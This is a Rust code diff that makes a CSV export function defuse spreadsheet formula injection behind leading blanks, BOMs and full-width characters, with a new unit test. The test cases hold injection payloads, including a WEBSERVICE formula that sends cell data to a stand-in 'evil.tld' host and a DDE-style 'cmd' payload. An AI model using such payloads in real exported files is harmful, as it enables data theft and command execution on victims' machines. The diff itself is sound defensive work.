@@ -396,9 +396,18 @@ fn exported_reference(reference: &str) -> &str {
 }
 
 /// Quotes a CSV field when it needs it (RFC 4180), and defuses text a spreadsheet would run as
-/// a formula, since memos come from other people.
+/// a formula, since memos come from other people. Spreadsheets skip leading blanks before
+/// deciding a cell is a formula, so the check looks past them (XCR-25).
 fn csv_field(s: &str) -> String {
-    let s = if s.starts_with(['=', '+', '-', '@', '\t', '\r']) {
+    let first = s
+        .trim_start_matches(|c: char| c.is_whitespace() || c == '\u{feff}')
+        .chars()
+        .next();
+    let formula = matches!(
+        first,
+        Some('=' | '+' | '-' | '@' | '\u{ff1d}' | '\u{ff0b}' | '\u{ff0d}' | '\u{ff20}')
+    );
+    let s = if formula || s.starts_with(['\t', '\r', '\n']) {
         format!("'{s}")
     } else {
         s.to_string()
@@ -573,6 +582,27 @@ mod tests {
             None,
         );
         assert!(csv.ends_with(",\"'=HYPERLINK(\"\"x\"\"), thanks\"\r\n"));
+    }
+
+    #[test]
+    fn tax_csv_defuses_formulas_behind_leading_blanks() {
+        for (memo, cell) in [
+            (
+                "=WEBSERVICE(\"http://evil.tld/\"&D2)",
+                "\"'=WEBSERVICE(\"\"http://evil.tld/\"\"&D2)\"",
+            ),
+            (
+                "   =WEBSERVICE(\"http://evil.tld/\"&D2)",
+                "\"'   =WEBSERVICE(\"\"http://evil.tld/\"\"&D2)\"",
+            ),
+            (" \u{a0}+1+cmd|x", "' \u{a0}+1+cmd|x"),
+            ("\u{feff}@SUM(A1)", "'\u{feff}@SUM(A1)"),
+            ("  \u{ff1d}1+1", "'  \u{ff1d}1+1"),
+            ("  plain note", "  plain note"),
+            ("-", "'-"),
+        ] {
+            assert_eq!(csv_field(memo), cell, "{memo:?}");
+        }
     }
 
     #[test]
